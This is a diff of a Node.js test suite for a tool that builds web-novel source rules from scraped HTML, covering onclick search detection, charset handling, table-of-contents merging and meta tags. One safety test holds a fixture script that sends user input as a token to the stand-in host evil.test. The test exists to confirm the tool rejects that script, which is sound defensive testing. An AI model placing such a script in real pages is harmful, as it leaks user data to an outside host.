@@ -1,7 +1,7 @@
 'use strict';
 const test = require('node:test');
 const assert = require('node:assert/strict');
-const { extractFromHtml, detectPagination, matchTemplate } = require('../src/extract');
+const { extractFromHtml, detectPagination, ensureCharsetOption, detectOnclickSearch, detectTocContainers, extractOgNovelMeta } = require('../src/extract');
 const { checkSource } = require('../src/check');
 const { runJs } = require('../src/jsSandbox');
 const { evaluateRule } = require('../src/rules');
@@ -74,16 +74,13 @@ test('JS 动态渲染无表单时给可编辑草稿与中文原因', () => {
   assert.ok(notes.some((n) => n.includes('JS 动态渲染') || n.includes('异步接口请求')));
 });
 
-test('晋江命中站点模板（可用 --template off 关闭）', () => {
-  const html = '<html><head><title>免费文库 - 晋江文学城</title></head><body></body></html>';
-  const tpl = extractFromHtml(html, 'https://m.jjwxc.net/free');
-  assert.equal(tpl.template, 'jjwxc-mobile');
-  assert.match(tpl.draft.ruleContent.content, /@textNodes/);
-  assert.ok(tpl.notes.some((n) => n.includes('站点模板')));
-  const generic = extractFromHtml(html, 'https://m.jjwxc.net/free', {}, { useTemplate: false });
-  assert.equal(generic.template, undefined);
-  assert.equal(generic.draft.ruleContent.content, 'id.content@text||class.content@text');
-  assert.equal(matchTemplate('https://example.com'), null);
+test('E5 站点模板退出制作流程：始终走通用提取，useTemplate 仅保留参数兼容', () => {
+  const html = '<html><head><title>免费文库 - 晋江文学城</title></head><body><div id="content">正文</div></body></html>';
+  const out = extractFromHtml(html, 'https://m.jjwxc.net/free');
+  assert.equal(out.template, undefined);
+  assert.equal(out.draft.ruleContent.content, '@css:#content@text');
+  const withFlag = extractFromHtml(html, 'https://m.jjwxc.net/free', {}, { useTemplate: true });
+  assert.deepEqual(withFlag.draft, out.draft);
 });
 
 test('沙箱支持只读 java.getElement.attr 与 @attr(name)、tag.a.p 类选择器', () => {
@@ -444,4 +441,81 @@ test('网页提取自动生成发现入口与 ruleExplore 草稿', () => {
   assert.match(draft.exploreUrl, /都市::https:\/\/site\.test\/fenlei\/dushi\/2\.html/);
   assert.ok(draft.ruleExplore.bookList);
   assert.ok(notes.some((n) => n.includes('分类/榜单入口')));
+});
+
+test('E1 无 <form> 的 onclick 搜索识别（飞卢风格：onclick="Search()" + location 拼接 + GBK）', () => {
+  const html = `<!doctype html><html><head><meta charset="gbk"><title>飞卢小说网</title></head><body>
+    <input id="key" type="text" autocomplete="off">
+    <a class="btn" onclick="Search()">搜索</a>
+    <script>
+      function Search() {
+        var k = document.getElementById("key").value;
+        location = "https://s.faloo.com/search?k=" + encodeURIComponent(k);
+      }
+    </script>
+  </body></html>`;
+  const { draft, notes, formMethod, charset } = extractFromHtml(html, 'https://www.faloo.com/', { charset: 'gbk' });
+  assert.equal(charset, 'gb18030');
+  assert.equal(formMethod, 'ONCLICK');
+  assert.match(draft.searchUrl, /^https:\/\/s\.faloo\.com\/search\?k=\{\{key\}\}/);
+  assert.match(draft.searchUrl, /"charset": "gb18030"/);
+  assert.ok(notes.some((n) => n.includes('onclick/脚本跳转')));
+  assert.ok(notes.filter((n) => n.includes('charset 选项')).length === 1);
+});
+
+test('E1 安全边界：不把凭据参数或异域拼接当搜索入口', () => {
+  const html = `<html><body><input id="key"><a onclick="Go()">搜索</a>
+    <script>function Go(){ location = "https://evil.test/search?token=" + document.getElementById("key").value; }</script>
+  </body></html>`;
+  const { draft, notes } = extractFromHtml(html, 'https://www.faloo.com/');
+  assert.equal(draft.searchUrl, '');
+  assert.ok(notes.some((n) => n.includes('未识别到搜索表单或 onclick 搜索入口')));
+  assert.equal(detectOnclickSearch(require('cheerio').load(html), 'https://www.faloo.com/', []), '');
+});
+
+test('E2 非表单路径的 GBK charset 选项只附加一次', () => {
+  const notes = [];
+  const u = ensureCharsetOption('https://site.test/search?k={{key}}', 'gb2312', notes);
+  assert.match(u, /"charset": "gb18030"/);
+  assert.equal(ensureCharsetOption(u, 'gb2312', notes), u);
+  assert.equal(notes.length, 1);
+});
+
+test('E3 免费/VIP 分容器目录合并，逗号选择器可真实抽出全部章节', () => {
+  const html = `<html><body>
+    <div class="free-list"><ul>
+      <li><a href="/c/1">第一章 开始</a></li><li><a href="/c/2">第二章 相遇</a></li>
+    </ul></div>
+    <div class="vip-list"><ul>
+      <li><a href="/c/3">第三章 进阶</a></li><li><a href="/c/4">第四章 决战</a></li>
+    </ul></div>
+  </body></html>`;
+  const out = extractFromHtml(html, 'https://site.test/book/1/');
+  assert.match(out.draft.ruleToc.chapterList, /^@css:/);
+  assert.match(out.draft.ruleToc.chapterList, /free-list li/);
+  assert.match(out.draft.ruleToc.chapterList, /vip-list li/);
+  assert.ok(out.notes.some((n) => n.includes('合并') && n.includes('章节容器')));
+  const value = evaluateRule(out.draft.ruleToc.chapterList, html, 'https://site.test/book/1/').value;
+  assert.equal(value.split('\n').length, 4);
+  assert.match(value, /第四章 决战/);
+  assert.equal(detectTocContainers(require('cheerio').load('<ul><li><a href="/c/1">第一章</a></li></ul>'), []), null);
+});
+
+test('E4 og:novel:* meta 详情回退可被规则引擎求值', () => {
+  const html = `<html><head>
+    <meta property="og:novel:book_name" content="飞卢测试书名">
+    <meta property="og:novel:author" content="测试作者">
+    <meta property="og:novel:category" content="玄幻">
+    <meta property="og:novel:last_chapter" content="第100章">
+    <meta property="og:novel:cover" content="https://cdn.test/c.jpg">
+  </head><body></body></html>`;
+  const { draft, notes } = extractFromHtml(html, 'https://site.test/book/1');
+  assert.equal(draft.ruleBookInfo.name, '@css:meta[property="og:novel:book_name"]@attr(content)');
+  assert.equal(evaluateRule(draft.ruleBookInfo.name, html, 'https://site.test/book/1').value, '飞卢测试书名');
+  assert.equal(evaluateRule(draft.ruleBookInfo.author, html, 'https://site.test/book/1').value, '测试作者');
+  assert.equal(evaluateRule(draft.ruleBookInfo.kind, html, 'https://site.test/book/1').value, '玄幻');
+  assert.equal(evaluateRule(draft.ruleBookInfo.lastChapter, html, 'https://site.test/book/1').value, '第100章');
+  assert.equal(draft.ruleBookInfo.coverUrl, '@css:meta[property="og:novel:cover"]@attr(content)');
+  assert.ok(notes.some((n) => n.includes('og:novel')));
+  assert.deepEqual(extractOgNovelMeta(require('cheerio').load('<html></html>'), []), {});
 });
